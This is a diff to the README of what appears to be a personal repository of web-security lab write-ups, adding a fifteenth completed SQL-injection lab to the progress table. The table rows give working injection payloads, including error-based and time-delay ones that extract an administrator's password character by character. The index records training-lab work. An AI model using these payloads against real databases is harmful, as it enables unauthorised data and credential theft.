@@ -6,7 +6,7 @@ Structured VAPT write-ups, Burp Suite workflows, exploitation proofs, and defens
 
 ---
 
-## Completed Labs (`14 / 18`)
+## Completed Labs (`15 / 18`)
 
 | # | Lab Title | Difficulty | Technique / Payload | Write-Up |
 | :-: | :--- | :--- | :--- | :--- |
@@ -24,3 +24,4 @@ Structured VAPT write-ups, Burp Suite workflows, exploitation proofs, and defens
 | 12 | Blind SQL injection with conditional errors | Practitioner | `'\|\|(SELECT CASE WHEN SUBSTR(password,1,1)='3' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')\|\|` | [View Write-Up](SQL-Injection/12-sqli-blind-conditional-errors.md) |
 | 13 | Visible error-based SQL injection | Practitioner | `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` | [View Write-Up](./SQL-Injection/13-sqli-visible-error-based.md) |
 | 14 | Blind SQL injection with time delays | Practitioner | `' \|\| (SELECT pg_SLEEP(10))--` | [View Write-Up](./SQL-Injection/14-sqli-blind-time-delays.md) |
+| 15 | Blind SQL injection with time delays and information retrieval | Practitioner | `' \|\| (SELECT CASE WHEN (username='administrator' AND SUBSTRING(password,1,1)='a') THEN pg_sleep(5) ELSE pg_sleep(-1) END FROM users)--` | [View Write-Up](./SQL-Injection/15-sqli-blind-time-delays-info-retrieval.md) |
